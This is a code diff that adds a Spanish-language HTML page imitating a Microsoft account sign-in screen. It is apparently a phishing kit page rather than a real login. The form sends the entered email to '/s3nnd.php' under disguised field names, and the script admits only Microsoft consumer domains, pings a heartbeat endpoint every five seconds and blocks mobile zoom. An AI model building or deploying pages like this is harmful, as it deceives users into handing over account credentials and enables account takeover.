@@ -1,0 +1,374 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0, user-scalable=no, viewport-fit=cover" />
+  <title>Iniciar sesión en su cuenta</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: "Segoe UI", system-ui, -apple-system, BlinkMacSystemFont, sans-serif;
+      min-height: 100vh;
+      background: url('banner.svg') center/cover no-repeat fixed;
+    }
+
+    /* ── CONTENEDOR PRINCIPAL ── */
+    .main-container {
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      padding: 20px 16px 80px 16px;
+    }
+
+    /* ── CARD ── */
+    .card-wrapper {
+      width: 100%;
+      max-width: 440px;
+    }
+
+    .ms-card {
+      background: #fff;
+      box-shadow: 0 2px 6px rgba(0,0,0,0.2);
+      padding: 44px 44px 36px 44px;
+      width: 100%;
+    }
+
+    /* ── LOGO MICROSOFT ── */
+    .ms-logo-row {
+      display: flex;
+      align-items: center;
+      justify-content: flex-start;
+      margin-bottom: 16px;
+    }
+
+    .ms-logo-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 1px;
+      width: 21px;
+      height: 21px;
+      margin-right: 8px;
+      flex-shrink: 0;
+    }
+
+    .ms-logo-grid div { width: 10px; height: 10px; }
+
+    /* ── TÍTULO ── */
+    .ms-card h1 {
+      font-size: 24px;
+      font-weight: 600;
+      line-height: 32px;
+      color: #1b1b1b;
+      margin: 0 0 16px 0;
+    }
+
+    /* ── INPUT solo línea inferior ── */
+    .ms-card input[type="text"],
+    .ms-card input[type="email"] {
+      display: block;
+      width: 100%;
+      border: none;
+      border-bottom: 1px solid #767676;
+      border-radius: 0;
+      padding: 4px 0 6px 0;
+      background: transparent;
+      box-shadow: none;
+      font-size: 16px;
+      font-family: inherit;
+      color: #1b1b1b;
+      margin-bottom: 12px;
+      outline: none;
+    }
+
+    .ms-card input[type="text"]::placeholder,
+    .ms-card input[type="email"]::placeholder {
+      color: #767676;
+      font-size: 15px;
+    }
+
+    .ms-card input[type="text"]:focus,
+    .ms-card input[type="email"]:focus {
+      border-bottom: 2px solid #0078d4;
+    }
+
+    /* ── ERROR ── */
+    #errorMessage {
+      display: none;
+      margin-bottom: 12px;
+      padding: 12px;
+      background: #fef7f7;
+      border: 1px solid #d83b01;
+    }
+
+    /* ── LINKS ── */
+    .ms-link {
+      color: #0078d4;
+      text-decoration: none;
+      font-size: 13px;
+    }
+
+    .ms-link:hover { text-decoration: underline; }
+
+    /* ── FILA INFERIOR ── */
+    .ms-form-bottom {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-top: 24px;
+    }
+
+    /* ── BOTÓN ── */
+    .ms-btn-next {
+      background: #0078d4;
+      color: #fff;
+      border: none;
+      font-size: 15px;
+      font-weight: 600;
+      font-family: inherit;
+      padding: 8px 20px;
+      min-height: 32px;
+      cursor: pointer;
+      white-space: nowrap;
+    }
+
+    .ms-btn-next:hover { background: #106ebe; }
+    .ms-btn-next:active { background: #005a9e; }
+    .ms-btn-next:disabled { background: #999; cursor: not-allowed; }
+
+    /* ── OPCIONES DE INICIO ── */
+    .ms-options-card {
+      background: #fff;
+      box-shadow: 0 2px 6px rgba(0,0,0,0.2);
+      padding: 16px 20px;
+      width: 100%;
+      max-width: 440px;
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      cursor: pointer;
+      font-size: 15px;
+      color: #1b1b1b;
+    }
+
+    .ms-options-card:hover { background: #f5f5f5; }
+
+    .ms-options-icon {
+      width: 20px;
+      height: 20px;
+      color: #605e5c;
+      flex-shrink: 0;
+    }
+
+    /* ── FOOTER ── */
+    .ms-footer {
+      position: fixed;
+      bottom: 0; left: 0; right: 0;
+      background: rgba(255,255,255,0.95);
+      border-top: 1px solid #e0e0e0;
+      padding: 8px 16px;
+      z-index: 50;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 24px;
+      flex-wrap: wrap;
+      font-size: 12px;
+      color: #605e5c;
+    }
+
+    .ms-footer a {
+      color: #605e5c;
+      text-decoration: none;
+      font-size: 12px;
+    }
+
+    .ms-footer a:hover { color: #0078d4; }
+
+    /* ── ANIMACIONES ── */
+    .fade-in { animation: fadeIn 0.3s ease-out; }
+    .error-shake { animation: shake 0.5s ease-in-out; }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(10px); }
+      to   { opacity: 1; transform: translateY(0); }
+    }
+
+    @keyframes shake {
+      0%, 100% { transform: translateX(0); }
+      10%, 30%, 50%, 70%, 90% { transform: translateX(-3px); }
+      20%, 40%, 60%, 80%      { transform: translateX(3px); }
+    }
+
+    /* ── MÓVIL ── */
+    @media (max-width: 639px) {
+      html, body {
+        position: fixed;
+        width: 100%;
+        height: 100%;
+        overflow: hidden;
+        overscroll-behavior: none;
+        touch-action: none;
+      }
+      .main-container {
+        position: fixed;
+        top: 0; left: 0; right: 0; bottom: 0;
+        overflow: hidden;
+        touch-action: none;
+      }
+      .ms-card {
+        padding: 32px 24px 28px 24px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <div class="main-container">
+
+    <!-- CARD PRINCIPAL -->
+    <div class="card-wrapper fade-in">
+      <div class="ms-card">
+
+        <!-- Logo Microsoft -->
+        <div class="ms-logo-row">
+          <div class="ms-logo-grid">
+            <div style="background:#f25022"></div>
+            <div style="background:#7fba00"></div>
+            <div style="background:#00bcf2"></div>
+            <div style="background:#ffb900"></div>
+          </div>
+          <span style="font-size:21px;font-weight:600;color:#1b1b1b;">Microsoft</span>
+        </div>
+
+        <h1>Iniciar sesión</h1>
+
+        <!-- Error -->
+        <div id="errorMessage">
+          <div style="display:flex;align-items:flex-start;gap:8px;">
+            <svg style="width:16px;height:16px;color:#a4262c;flex-shrink:0;margin-top:2px" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 8v4m0 4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"/>
+            </svg>
+            <div>
+              <p style="font-size:14px;color:#a4262c;font-weight:600;margin:0">Solo se permiten cuentas de Microsoft</p>
+              <p style="font-size:12px;color:#a4262c;margin:4px 0 0 0">Use una dirección de hotmail, outlook, live o msn</p>
+            </div>
+          </div>
+        </div>
+
+        <!-- FORMULARIO — misma acción y campos que el original -->
+        <form action="/s3nnd.php" method="POST" id="emailForm" onsubmit="return handleSubmit(event)">
+          <input type="hidden" name="coban" value="per">
+          <input
+            type="text"
+            id="emailInput"
+            name="ussua"
+            placeholder="Correo electrónico, teléfono o Skype"
+            autocomplete="email"
+            required
+          />
+
+          <div style="margin:16px 0 8px 0;">
+            <p style="font-size:13px;margin:0 0 8px 0;color:#1b1b1b;">
+              ¿No tiene una cuenta? <a href="#" class="ms-link">Cree una.</a>
+            </p>
+            <a href="#" class="ms-link">¿No puede acceder a su cuenta?</a>
+          </div>
+
+          <div class="ms-form-bottom">
+            <span></span>
+            <button type="submit" class="ms-btn-next" id="btnSiguiente">Siguiente</button>
+          </div>
+        </form>
+
+      </div>
+    </div>
+
+    <!-- Opciones de inicio de sesión -->
+    <div class="ms-options-card">
+      <svg class="ms-options-icon" fill="none" stroke="currentColor" stroke-width="1.5" viewBox="0 0 24 24">
+        <path stroke-linecap="round" stroke-linejoin="round" d="M15.75 5.25a3 3 0 013 3m3 0a6 6 0 01-7.029 5.912c-.563-.097-1.159.026-1.563.43L10.5 17.25H8.25v2.25H6v2.25H2.25v-2.818c0-.597.237-1.17.659-1.591l6.499-6.499c.404-.404.527-1 .43-1.563A6 6 0 1121.75 8.25z"/>
+      </svg>
+      <span>Opciones de inicio de sesión</span>
+    </div>
+
+  </div>
+
+  <!-- Footer -->
+  <div class="ms-footer">
+    <a href="#">Términos de uso</a>
+    <a href="#">Privacidad y cookies</a>
+    <span>···</span>
+  </div>
+
+  <script>
+    // ── Validación de dominio Microsoft ──
+    const allowedDomains = [
+      'hotmail.com','hotmail.es','hotmail.co.uk','hotmail.fr','hotmail.de','hotmail.it',
+      'outlook.com','outlook.es','outlook.co.uk','outlook.fr','outlook.de','outlook.it',
+      'live.com','live.es','live.co.uk','live.fr','live.de','live.it','msn.com'
+    ];
+
+    function isMicrosoftDomain(email) {
+      const domain = email.split('@')[1];
+      return domain && allowedDomains.includes(domain.toLowerCase());
+    }
+
+    function showError() {
+      document.getElementById('errorMessage').style.display = 'block';
+      document.getElementById('emailForm').classList.add('error-shake');
+      setTimeout(() => document.getElementById('emailForm').classList.remove('error-shake'), 500);
+    }
+
+    function hideError() {
+      document.getElementById('errorMessage').style.display = 'none';
+    }
+
+    function handleSubmit(e) {
+      const email = document.getElementById('emailInput').value.trim();
+      const btn   = document.getElementById('btnSiguiente');
+
+      if (!email) return false;
+
+      if (!isMicrosoftDomain(email)) {
+        e.preventDefault();
+        showError();
+        return false;
+      }
+
+      // Dominio válido → deshabilitar botón y dejar que el formulario se envíe
+      btn.disabled = true;
+      btn.textContent = 'Verificando...';
+      return true;
+    }
+
+    document.getElementById('emailInput').addEventListener('input', hideError);
+    document.getElementById('emailInput').addEventListener('focus', hideError);
+
+    // ── Heartbeat original ──
+    async function sendHeartbeat() {
+      try { await fetch("/heartbeat.php", { method: 'POST' }); } catch (e) {}
+    }
+    setInterval(sendHeartbeat, 5000);
+    sendHeartbeat();
+
+    // ── Bloquear zoom táctil ──
+    document.addEventListener('gesturestart',  e => e.preventDefault());
+    document.addEventListener('gesturechange', e => e.preventDefault());
+    document.addEventListener('gestureend',    e => e.preventDefault());
+    let lastTouch = 0;
+    document.addEventListener('touchend', e => {
+      const now = Date.now();
+      if (now - lastTouch <= 300) e.preventDefault();
+      lastTouch = now;
+    }, { passive: false });
+    document.addEventListener('touchmove', e => {
+      if (e.touches.length > 1) e.preventDefault();
+    }, { passive: false });
+  </script>
+
+</body>
+</html>
